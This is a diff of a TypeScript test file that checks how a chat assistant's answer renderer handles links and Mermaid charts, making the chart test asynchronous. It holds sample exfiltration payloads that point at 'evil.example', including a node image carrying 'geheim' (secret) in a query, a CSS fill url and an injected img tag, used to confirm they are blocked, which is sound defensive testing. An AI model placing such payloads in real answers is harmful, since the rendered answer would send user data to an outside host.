@@ -36,16 +36,18 @@ describe('links in an answer of the assistant', () => {
     expect(link('//evil.example/download')).toBeUndefined();
   });
 
-  it('draws a chart, but not one that fetches something', () => {
-    const drawn = (chart: string) => {
+  it('draws a chart, but not one that fetches something', async () => {
+    const drawn = async (chart: string) => {
       vi.mocked(mermaid.render).mockClear().mockResolvedValue({ svg: '<svg></svg>', diagramType: 'flowchart' });
       answer(`\`\`\`mermaid\n${chart}\n\`\`\``);
+      // Mermaid itself comes in when there is a chart to draw.
+      await vi.dynamicImportSettled();
       return vi.mocked(mermaid.render).mock.calls.length > 0;
     };
-    expect(drawn('graph TD\n  A[Doel<br/>2027] --> B[Maatregel]')).toBe(true);
-    expect(drawn('graph TD\n  A@{ img: "//evil.example/?q=geheim" }')).toBe(false);
-    expect(drawn('graph TD\n  A --> B\n  style A fill:url(//evil.example/x)')).toBe(false);
-    expect(drawn('graph TD\n  A["<img src=//evil.example/x>"]')).toBe(false);
+    expect(await drawn('graph TD\n  A[Doel<br/>2027] --> B[Maatregel]')).toBe(true);
+    expect(await drawn('graph TD\n  A@{ img: "//evil.example/?q=geheim" }')).toBe(false);
+    expect(await drawn('graph TD\n  A --> B\n  style A fill:url(//evil.example/x)')).toBe(false);
+    expect(await drawn('graph TD\n  A["<img src=//evil.example/x>"]')).toBe(false);
   });
 
   it('does not fetch an image by itself', () => {
